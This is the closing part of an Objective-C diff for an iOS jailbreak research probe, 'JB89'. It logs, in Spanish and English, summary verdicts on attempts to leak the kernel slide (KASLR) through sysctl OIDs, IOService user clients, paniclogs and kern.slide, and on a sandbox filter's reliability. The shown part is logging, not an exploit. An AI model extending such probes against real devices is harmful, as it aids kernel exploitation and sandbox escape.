+            e89_emit_hot(@"JB89-E: NOTE kern.slide is a 4-byte CTLTYPE_INT boolean in XNU, so any");
+            e89_emit_hot(@"JB89-E: slide candidate must be cross-checked against the raw hex above.");
+        }
+        if ([e89_verdict isEqualToString:@"NO_BYPASS"] ||
+            [e89_verdict isEqualToString:@"METADATA_ONLY_AS_PREDICTED"] ||
+            [e89_verdict isEqualToString:@"NO_BYPASS_SOME_LEAVES_NEVER_DENIED"]) {
+            e89_emit_hot(@"JB89-E: this is the PREDICTED outcome, not a defect - the by-OID front door");
+            e89_emit_hot(@"JB89-E: shares sysctl_root()'s reconstructed-name MAC check. Surface closed.");
+        }
+
+        // ═════════════════════════ RESUMEN JB89 ═════════════════════════════
+        // Las cinco respuestas en una sola linea, para que el log del dispositivo
+        // sea legible aunque el watchdog mate la app justo despues.
+        NSString *jb89_verdict = [NSString stringWithFormat:
+            @"FOLLOWUP89_A%d_B%ld_C%d_D%d_E%d",
+            a89_filter13_trustworthy, b89_named, c89_opened, d89_panic_candidates, e89_slide_found];
+        results[@"verdict"] = jb89_verdict;
+
+        log(@"JB89: ================= RESUMEN =================");
+        log([NSString stringWithFormat:@"JB89: A filtro13   llamadas=%d allow=%d deny=%d err=%d confiable=%d  (%@)",
+             a89_calls, a89_allow, a89_deny, a89_err, a89_filter13_trustworthy, a89_verdict]);
+        log([NSString stringWithFormat:@"JB89: B sysctl-OID  sondeos=%ld nombrados=%ld leidos=%ld kptr=%ld meta_mask=0x%02lx  (%@)",
+             b89_probed, b89_named, b89_read, b89_kptr, b89_meta_mask, b89_verdict]);
+        log([NSString stringWithFormat:@"JB89: C IOService   match=%d servicios=%d abiertos=%d fallos=%d  (%@)",
+             c89_matched, c89_services_found, c89_opened, c89_open_fail, c89_verdict]);
+        log([NSString stringWithFormat:@"JB89: D CrashRep    entradas=%d candidatos=%d subdirs=%d releak=%d marcadores=%d  (%@)",
+             d89_entries, d89_panic_candidates, d89_subdirs, d89_releak_ok, d89_markers_found, d89_dverdict]);
+        log([NSString stringWithFormat:@"JB89: E kern.slide  intentos=%d ok=%d denegados=%d slide=%d  (%@)",
+             e89_tries, e89_ok, e89_denied, e89_slide_found, e89_verdict]);
+        log([NSString stringWithFormat:@"JB89: VEREDICTO: %@", jb89_verdict]);
+
+        // Lecturas que es facil equivocar, dichas explicitamente para que el log
+        // no se interprete mejor de lo que midio.
+        if (a89_filter13_trustworthy == 0) {
+            log(@"JB89: AVISO: el filtro 13 NO quedo demostrado como confiable.");
+            log(@"JB89: AVISO: entonces el ALLOW de iokit-open en JB88 no sirve como evidencia.");
+        }
+        if (d89_markers_found > 0) {
+            log(@"JB89: AVISO: un slide hallado en un paniclog pertenece a un arranque YA TERMINADO.");
+            log(@"JB89: AVISO: KASLR se re-sortea en cada boot. NO aplica al kernel actual.");
+        }
+
+        isr_append_log(@"JB89-followup.log",
+                       [NSString stringWithFormat:@"VEREDICTO: %@", jb89_verdict]);
+        isr_append_log(@"JB89-followup.log", @"===== JB89 seguimiento KASLR: fin =====");
+        isr_checkpoint(@"JB89-followup-checkpoint.json", results);
+        log(@"JB89: [OK] Completado.");
+        done(results);
+    });
+}
